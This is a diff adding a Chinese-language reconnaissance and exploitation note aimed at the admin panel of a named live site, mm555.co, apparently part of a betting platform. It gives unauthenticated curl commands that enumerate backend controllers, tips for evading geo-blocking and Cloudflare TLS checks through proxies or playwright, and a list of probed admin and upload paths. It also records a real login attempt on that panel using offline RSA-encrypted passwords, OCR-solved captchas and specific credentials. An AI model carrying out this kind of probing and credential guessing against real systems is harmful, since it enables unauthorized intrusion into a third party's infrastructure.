@@ -1,0 +1,38 @@
+## 前置条件
+- 目标为 mm555.co 白标盘族的管理线 vhost（根路径返回「管理员登录」页，nginx/1.18.0 Ubuntu 回源）。
+- 出口 IP 需在允许地区（TW/HK/CN 等，US 出口会被 geo 403 封；实测 CliProxy TW 网关放行）。
+- 无需任何账号/凭据/Cookie。
+
+## 请求与判据
+1) 确认管理线：
+   GET / → HTTP 200 / ~8364B，<title>管理员登录</title>；内联 JS 定义 POST /Member/AjaxLogin（account/password(RSA)/code/mfacode）、GET /Free/VCode、JSEncrypt 1024-bit RSA 公钥（页内 textarea#pubkey）。登录成功 window.location.href=x.Url（服务端下发落点）。
+
+2) 核心：未认证枚举后台控制器（302 + ReturnUrl 回显即命中）：
+   curl -sk https://<ADMIN_HOST>/System/Index -D -
+   → HTTP/1.1 302 Found
+     Location: /Member/Login?ReturnUrl=/System/Index
+   curl -sk https://<ADMIN_HOST>/Home/Index -D -
+   → 302 Location: /Member/Login?ReturnUrl=/Home/Index
+   即后台真实 MVC 控制器为 System 与 Home，登录后入口二者之一（具体落点由账号角色决定，x.Url 下发）。
+   注意：即便带 X-Requested-With: XMLHttpRequest + Accept: application/json 或改 POST，仍 302——鉴权中间件统一重定向，无 JSON 401。
+
+3) 登录接口形态：
+   GET /Member/AjaxLogin → HTTP 405 Method Not Allowed（仅 POST）。
+
+4) 证否面（本盘全 404/0B，别再枚举）：
+   /Admin/{Index,Home,Main,Welcome,Upload,GetMenu}、/Manager/{Index,Home,Main,AjaxLogin}、/Manage/Index、/System/{Login,Logout,Default,Desktop,User,UserList,Manager,ManagerList,Role,Setting,Config,Upload,Log,Betting,Order,Report,Member,Notice,AjaxLogin,GetMenu,Index2}、/Upload/Index、/UploadFile、/FileUpload、/common/upload、/ajax/upload、/swagger/index.html、/robots.txt、/favicon.ico
+   /Free/* 仅 VCode 存在（200/1681B JPEG），其余 GetServerTime/GetLottery/GetNotice/GetKjData/GetOpenTime/GetCurrentPk/CurrentPk/GetSysInfo/GetConfig/GetDomain/GetAds/GetBanner/GetNewestLottery 全 404。
+
+## 实际利用验证（离线登录尝试，2026-11-15 08:29Z）
+- 取登录页 RSA 公钥（MIGeMA0GCSq...wPpk3jyb/K/XKefJAgMBAAE=），python Cryptodome PKCS1_v1_5 离线加密密码 + ddddocr 识别 4 位验证码，POST /Member/AjaxLogin：
+  mp555/As123123（及 As123123q1）→ {"State":-1,"Msg":"用户名或密码不正确!"}
+- 结论：用户线会员账号在管理线无效（账号体系独立/另有 admin 白名单），本信息泄露不直接转化为后台权限，价值在于锁定唯一攻击面（AjaxLogin）与排除全部常规后台/上传路径。
+
+## 失败时的常见原因
+- 403/11566B geo 页：出口 IP 被地理封禁，换 TW/HK/CN 出口。
+- /System/Index 返回 JSON 401 而非 302：部署已改，ReturnUrl 回显结论对该时点后不成立。
+- /Admin/*、/Manager/* 或上传路由返回非 404：部署新增路由，同样需重新评估。
+- curl 直连被 CF TLS 指纹挑战拦下时改走浏览器/playwright 通道或可用代理。
+
+## 证伪条件
+若后续部署新增 /Admin/*、/Manager/* 或上传路由并返回非 404，或 /System/Index 改为 JSON 401 不再回显 ReturnUrl，则本结论对该时点后的资产不成立。
